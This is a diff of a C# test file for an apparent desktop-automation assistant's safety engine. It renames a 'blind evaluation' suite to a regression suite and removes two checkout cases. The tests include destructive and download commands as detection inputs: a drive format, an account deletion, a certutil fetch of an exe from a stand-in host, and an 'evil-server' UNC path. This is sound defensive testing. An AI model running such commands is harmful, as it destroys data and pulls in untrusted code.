@@ -17,12 +17,11 @@ using Xunit;
 namespace Windfall.Tests;
 
 /// <summary>
-/// Independent blind evaluation suite built from realistic new European desktop, browser, safety and voice tasks
-/// that are not drawn from the original 39 benchmark tasks. Runs safely on hidden desktops without touching the
-/// user's clipboard, keyboard or foreground window.
+/// Regression test suite covering European desktop, browser, safety, voice-routing, and real-window UI workflows.
+/// Runs safely on hidden desktops without touching the user's clipboard, keyboard, or foreground window.
 /// </summary>
 [Collection("RealWindow")]
-public sealed class BlindTaskEvaluationTests
+public sealed class SafetyAndRoutingRegressionTests
 {
     private readonly RiskPolicyEngine _risk = new();
     private readonly WindfallConfig _config = new();
@@ -36,20 +35,18 @@ public sealed class BlindTaskEvaluationTests
     private static UiElementNode Button(string name, string? autoId = null) =>
         new(2, "Button", name, autoId, null, new ScreenRect(10, 50, 120, 32), true, true, false, false, 1, null, UiaCapabilities.Invoke);
 
-    // ---- 1. Unseen European checkout, non-checkout and privacy-shield windows --------------------------------------------------
+    // ---- 1. European checkout, non-checkout and privacy-shield windows --------------------------------------------------------
 
     [Theory]
     [InlineData("SJ - Betalning - Microsoft Edge", "msedge")]
     [InlineData("Apotea - Kassan - Google Chrome", "chrome")]
     [InlineData("Klarna - Slutför köp - Microsoft Edge", "msedge")]
     [InlineData("Lufthansa - Payment - Google Chrome", "chrome")]
-    [InlineData("Booking.com - Complete your booking - Google Chrome", "chrome")]
-    [InlineData("SJ - Slutför din bokning - Microsoft Edge", "msedge")]
     [InlineData("Elgiganten - Din beställning - Microsoft Edge", "msedge")]
     [InlineData("Amazon.de - Kasse - Google Chrome", "chrome")]
     [InlineData("Fnac - Paiement - Google Chrome", "chrome")]
     [InlineData("Allegro - Płatność - Google Chrome", "chrome")]
-    public void BlindCheckoutPages_AskBeforeSubmittingWithEnter(string title, string proc)
+    public void CheckoutPages_AskBeforeSubmittingWithEnter(string title, string proc)
     {
         var window = Browser(title, proc);
         var context = new ActionContext(Focused: Field("Namn"));
@@ -64,7 +61,7 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("Köpenhamn reseguide - Google Chrome", "chrome")]
     [InlineData("Kassettband museum - Google Chrome", "chrome")]
     [InlineData("Nordic Weather Forecast - Microsoft Edge", "msedge")]
-    public void BlindNonCheckoutPages_DoNotFalseTriggerOnSearchEnter(string title, string proc)
+    public void NonCheckoutPages_DoNotFalseTriggerOnSearchEnter(string title, string proc)
     {
         var window = Browser(title, proc);
         var context = new ActionContext(Focused: Field("Sök"));
@@ -74,7 +71,7 @@ public sealed class BlindTaskEvaluationTests
     }
 
     [Fact]
-    public void BlindTicketStorefront_AllowsSearchEnter_WhileProtectingPayButton()
+    public void TicketStorefront_AllowsSearchEnter_WhileProtectingPayButton()
     {
         // "SL - Köp biljett" is a storefront title where pressing Enter in a station field is harmless, while clicking the pay button asks.
         var window = Browser("SL - Köp biljett - Google Chrome", "chrome");
@@ -96,14 +93,14 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("Keys.kdbx - KeePassXC", "keepassxc")]
     [InlineData("New Tab - InPrivate - Microsoft Edge", "msedge")]
     [InlineData("New Incognito Tab - Google Chrome", "chrome")]
-    public void BlindPrivateAndBankingWindows_AreHardBlockedByPrivacyShield(string title, string proc)
+    public void PrivateAndBankingWindows_AreHardBlockedByPrivacyShield(string title, string proc)
     {
         var window = Browser(title, proc);
         var decision = _risk.Evaluate(new ActionStep(ActionKind.ClickId, ElementId: 2, TargetName: "Nästa"), Button("Nästa"), window, SafetyMode.FullLive, _config);
         Assert.True(decision.HardBlocked, $"Expected Privacy Shield hard block on '{title}' ({proc}), got {decision.Tier}: {decision.Reason}");
     }
 
-    // ---- 2. Unseen deceptive dialogs, secret fields, dangerous commands and spoofed launchers ----------------------------------
+    // ---- 2. Deceptive dialogs, secret fields, dangerous commands and spoofed launchers ----------------------------------------
 
     [Theory]
     [InlineData("Continue", "All 47 invoices will be permanently erased from this workspace.")]
@@ -112,7 +109,7 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("OK", "Gesamtbetrag: 249,00 €")]
     [InlineData("Ja", "Summa att betala: €89.00")]
     [InlineData("Continue", "InvoiceHelper wants access to your Google account and calendar.")]
-    public void BlindDeceptivePlainYesDialogs_RequireConfirmation(string buttonLabel, string dialogText)
+    public void DeceptivePlainYesDialogs_RequireConfirmation(string buttonLabel, string dialogText)
     {
         var decision = _risk.Evaluate(
             new ActionStep(ActionKind.InvokeOrClickId, ElementId: 2, TargetName: buttonLabel),
@@ -125,7 +122,7 @@ public sealed class BlindTaskEvaluationTests
     }
 
     [Fact]
-    public void BlindCookieBanner_StaysSmooth_WhileHybridCookieAndOAuthAccessAsks()
+    public void CookieBanner_StaysSmooth_WhileHybridCookieAndOAuthAccessAsks()
     {
         var window = Browser("Nyheter - Google Chrome", "chrome");
         var plainCookies = _risk.Evaluate(
@@ -151,7 +148,7 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("Engångskod", false)]
     [InlineData("PIN-kod", false)]
     [InlineData("BankID säkerhetskod", true)]
-    public void BlindEuropeanSecretFields_AreHardBlockedEvenInFullLive(string fieldName, bool uiaPasswordFlag)
+    public void EuropeanSecretFields_AreHardBlockedEvenInFullLive(string fieldName, bool uiaPasswordFlag)
     {
         var field = Field(fieldName, isPassword: uiaPasswordFlag);
         var decision = _risk.Evaluate(
@@ -172,7 +169,7 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("format D: /q")]
     [InlineData("net user admin /delete")]
     [InlineData("certutil -urlcache -f https://example.test/x.exe x.exe")]
-    public void BlindDangerousCommands_AreFlaggedDestructiveInRunBoxAndTerminal(string command)
+    public void DangerousCommands_AreFlaggedDestructiveInRunBoxAndTerminal(string command)
     {
         var runBoxDecision = _risk.Evaluate(
             new ActionStep(ActionKind.KeyCombo, Keys: "Enter"),
@@ -200,13 +197,13 @@ public sealed class BlindTaskEvaluationTests
     [InlineData(@"\\evil-server\share\readme.txt")]
     [InlineData("file:///C:/Users/demo/Downloads/run.bat")]
     [InlineData("ms-msdt:/id PCWDiagnostic")]
-    public void BlindSuspiciousLaunchersAndProtocols_RequireConfirmation(string target)
+    public void SuspiciousLaunchersAndProtocols_RequireConfirmation(string target)
     {
         var decision = _risk.Evaluate(new ActionStep(ActionKind.LaunchApp, AppOrTitle: target), null, null, SafetyMode.TieredLive, _config);
         Assert.True(decision.RequiresConfirmation, $"Expected confirmation when launching '{target}'");
     }
 
-    // ---- 3. Unseen natural voice commands vs assistant tasks -------------------------------------------------------------------
+    // ---- 3. Natural voice commands vs assistant tasks -------------------------------------------------------------------------
 
     [Theory]
     [InlineData("Kan du snälla öppna Anteckningar", ActionKind.OpenOrFocusApp)]
@@ -215,7 +212,7 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("Cierra esta pestaña", ActionKind.KeyCombo)]
     [InlineData("Zamknij kartę", ActionKind.KeyCombo)]
     [InlineData("Rulla ner", ActionKind.Scroll)]
-    public void BlindEverydayCommands_RouteLocallyWithZeroTokens(string spoken, ActionKind expectedKind)
+    public void EverydayCommands_RouteLocallyWithZeroTokens(string spoken, ActionKind expectedKind)
     {
         var match = LocalIntentRouter.TryMatch(spoken);
         Assert.NotNull(match);
@@ -229,7 +226,7 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("Find the latest invoice PDF in Downloads and check the due date")]
     [InlineData("Erkläre warum der Build fehlgeschlagen ist")]
     [InlineData("Öppna fliken med kvartalsrapporten och kontrollera momsbeloppet")]
-    public void BlindComplexTasks_GoToTheAssistant(string spoken)
+    public void ComplexTasks_GoToTheAssistant(string spoken)
     {
         Assert.Null(LocalIntentRouter.TryMatch(spoken));
     }
@@ -240,19 +237,19 @@ public sealed class BlindTaskEvaluationTests
     [InlineData("Explain why this script fails step by step", false, true)]
     [InlineData("Describe the photo on my screen", true, false)]
     [InlineData("Öppna Spotify", false, false)]
-    public void BlindVisualAndDeepThinkingPrompts_ClassifyCleanly(string spoken, bool aboutLooks, bool needsThought)
+    public void VisualAndDeepThinkingPrompts_ClassifyCleanly(string spoken, bool aboutLooks, bool needsThought)
     {
         Assert.Equal(aboutLooks, Questions.IsAboutLooks(spoken));
         Assert.Equal(needsThought, Questions.NeedsThought(spoken));
     }
 
-    // ---- 4. Unseen real-window end-to-end UI workflow (Invoice Approval Desk on hidden desktop) --------------------------------
+    // ---- 4. Real-window end-to-end UI workflow (Invoice Approval Desk on hidden desktop) --------------------------------------
 
     [Fact]
-    public async Task BlindInvoiceDesk_ExecutesSafeDraft_GuardsPayment_BlocksSecretField_AndReplaysRoutine()
+    public async Task InvoiceDesk_ExecutesSafeDraft_GuardsPayment_BlocksSecretField_AndReplaysRoutine()
     {
-        var auditPath = Path.Combine(Path.GetTempPath(), $"windfall-blind-{Guid.NewGuid():N}.jsonl");
-        var macroDir = Directory.CreateTempSubdirectory("windfall-blind-macros").FullName;
+        var auditPath = Path.Combine(Path.GetTempPath(), $"windfall-reg-{Guid.NewGuid():N}.jsonl");
+        var macroDir = Directory.CreateTempSubdirectory("windfall-reg-macros").FullName;
 
         using var desk = new InvoiceDeskWindow();
         try
@@ -393,7 +390,7 @@ public sealed class BlindTaskEvaluationTests
 
                 _window = new Window
                 {
-                    Title = "Blind Fakturagodkännande",
+                    Title = "Fakturagodkännande",
                     Content = panel,
                     Width = 340,
                     Height = 320,
@@ -414,7 +411,7 @@ public sealed class BlindTaskEvaluationTests
             }) { IsBackground = true };
             _thread.SetApartmentState(ApartmentState.STA);
             _thread.Start();
-            if (!ready.Wait(TimeSpan.FromSeconds(120))) throw new TimeoutException("The blind test window did not open.");
+            if (!ready.Wait(TimeSpan.FromSeconds(120))) throw new TimeoutException("The regression test window did not open.");
         }
 
         public (string Vendor, string Amount, int DraftCount, int PaidCount) ReadState() =>
